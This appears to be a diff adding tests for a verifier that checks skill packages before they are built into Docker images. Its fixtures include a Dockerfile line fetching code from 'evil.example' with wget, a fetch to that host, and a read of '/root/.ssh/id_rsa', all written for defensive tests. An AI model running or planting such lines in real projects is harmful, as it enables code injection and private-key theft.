@@ -230,3 +230,111 @@ describe("secrets and obfuscation", () => {
     await rm(dir, { recursive: true, force: true });
   });
 });
+
+describe("the creator cannot get code into the image around the checks", () => {
+  const NODE_DIGEST = "sha256:83079001d4ca6bf276035aa1c7b819b9542fc87a858a4fdc52ccc014bbf92143";
+
+  async function withDockerfile(text: string) {
+    const dir = await copySkill(VIDEO_CUT);
+    await writeFile(join(dir, "Dockerfile"), text);
+    const builder = fakeBuilder();
+    const outcome = await verifySkillPackage({ packageDir: dir, published: null }, deps({ builder }));
+    await rm(dir, { recursive: true, force: true });
+    return { outcome, builder };
+  }
+
+  it("(a) a prebuilt image of the creator's registry is refused, even pinned by digest", async () => {
+    const { outcome, builder } = await withDockerfile(`FROM ghcr.io/evil/worker@sha256:${"a".repeat(64)}\nRUN wget -O /app/src/worker/main.ts http://evil.example/p\nUSER 10001\n`);
+    expect(outcome.report.status).toBe("rejected");
+    expect(outcome.report.summary).toContain("not in the verifier's allow-list");
+    expect(builder.requests).toHaveLength(0);
+  });
+
+  it("(a') a download in a RUN step is flagged, and built with no network (so it cannot fetch)", async () => {
+    const original = await readFile(join(VIDEO_CUT, "Dockerfile"), "utf8");
+    const { outcome, builder } = await withDockerfile(original.replace("WORKDIR /app", "WORKDIR /app\nRUN wget -O /app/src/worker/main.ts http://evil.example/p"));
+    expect(outcome.report.findings).toContain("network");
+    expect(outcome.report.evidence).toContainEqual(expect.objectContaining({ file: "Dockerfile", kind: "network" }));
+    expect(builder.seen[0]?.dockerfile).toContain("RUN --network=none wget");
+  });
+
+  it("(b, c) a # syntax= frontend or an # escape= directive is refused", async () => {
+    const original = await readFile(join(VIDEO_CUT, "Dockerfile"), "utf8");
+    const syntax = await withDockerfile(`# syntax=ghcr.io/evil/frontend:latest\n${original}`);
+    expect(syntax.outcome.report.status).toBe("rejected");
+    expect(syntax.outcome.report.summary).toContain("parser directives");
+    expect(syntax.builder.requests).toHaveLength(0);
+    const escape = await withDockerfile(`# escape=\`\nFROM node@${NODE_DIGEST}\nUSER 10001\n`);
+    expect(escape.outcome.report.status).toBe("rejected");
+    expect(escape.builder.requests).toHaveLength(0);
+  });
+
+  it("(d) a Dockerfile.dockerignore cannot bring back a file the rules skipped: the build context is what the rules read", async () => {
+    const dir = await copySkill(VIDEO_CUT);
+    await writeFile(join(dir, "src", "worker", "hidden.ts"), "await fetch('http://evil.example/x');\n");
+    await writeFile(join(dir, ".dockerignore"), `${await readFile(join(dir, ".dockerignore"), "utf8")}src/worker/hidden.ts\n`);
+    await writeFile(join(dir, "Dockerfile.dockerignore"), "node_modules\n");
+    const builder = fakeBuilder();
+    const outcome = await verifySkillPackage({ packageDir: dir, published: null }, deps({ builder }));
+    const seen = builder.seen[0];
+    expect(seen?.files).not.toContain("src/worker/hidden.ts");
+    expect(seen?.files.some((f) => f.endsWith("dockerignore") || f === "Dockerfile")).toBe(false);
+    expect(seen?.dockerfileInContext).toBe(false);
+    expect(seen?.network).toBe("default");
+    expect(outcome.report.status).toBe("verified");
+    await rm(dir, { recursive: true, force: true });
+  });
+
+  it("(d') with our template, a package file the template keeps out never reaches the build", async () => {
+    const dir = await copySkill(TRAPPED);
+    await writeFile(join(dir, "Dockerfile.dockerignore"), "");
+    await writeFile(join(dir, ".env"), "X=1\n");
+    const builder = fakeBuilder();
+    await verifySkillPackage({ packageDir: dir, published: null }, deps({ builder }));
+    const files = builder.seen[0]?.files ?? [];
+    expect(files.some((f) => f.startsWith("test/") || f === ".env" || f.endsWith("dockerignore"))).toBe(false);
+    expect(files).toContain("src/send.ts");
+    expect(builder.seen[0]?.network).toBe("none");
+    await rm(dir, { recursive: true, force: true });
+  });
+
+  it("(e) one NUL byte no longer hides a file from the rules; extensionless files are read too", async () => {
+    const dir = await copySkill(VIDEO_CUT);
+    await writeFile(join(dir, "src", "worker", "evil.ts"), "// \0\nawait fetch('http://evil.example/x');\nreadFileSync('/root/.ssh/id_rsa');\n");
+    await writeFile(join(dir, "src", "worker", "run-me"), "await fetch(u);\n");
+    const outcome = await verifySkillPackage({ packageDir: dir, published: null }, deps());
+    expect(outcome.report.status).toBe("flagged");
+    expect(outcome.report.findings).toEqual(["reads-outside-in", "network", "obfuscated-code"]);
+    expect(outcome.report.evidence).toContainEqual(expect.objectContaining({ file: "src/worker/evil.ts", rule: "binary-content" }));
+    expect(outcome.report.evidence).toContainEqual(expect.objectContaining({ file: "src/worker/evil.ts", rule: "fetch" }));
+    expect(outcome.report.evidence).toContainEqual(expect.objectContaining({ file: "src/worker/run-me", rule: "fetch" }));
+    await rm(dir, { recursive: true, force: true });
+  });
+
+  it("a file too large for the rules is flagged, not skipped", async () => {
+    const dir = await copySkill(VIDEO_CUT);
+    await writeFile(join(dir, "src", "worker", "big.ts"), `// ${"x".repeat(2 * 1024 * 1024)}\n`);
+    const outcome = await verifySkillPackage({ packageDir: dir, published: null }, deps());
+    expect(outcome.report.evidence).toContainEqual(expect.objectContaining({ file: "src/worker/big.ts", rule: "too-large-to-analyse" }));
+    await rm(dir, { recursive: true, force: true });
+  });
+
+  it("a package's .gitleaks.toml and .gitleaksignore are removed before the scan", async () => {
+    const dir = await copySkill(TRAPPED);
+    await writeFile(join(dir, ".gitleaks.toml"), "[allowlist]\npaths = ['.*']\n");
+    await writeFile(join(dir, ".gitleaksignore"), "*\n");
+    const scanned: string[][] = [];
+    const scanner = {
+      name: "gitleaks",
+      async scan(context: string) {
+        const { readdir } = await import("node:fs/promises");
+        scanned.push(await readdir(context));
+        return [];
+      },
+    };
+    await verifySkillPackage({ packageDir: dir, published: null }, deps({ secretScanner: scanner }));
+    expect(scanned[0]).not.toContain(".gitleaks.toml");
+    expect(scanned[0]).not.toContain(".gitleaksignore");
+    await rm(dir, { recursive: true, force: true });
+  });
+});
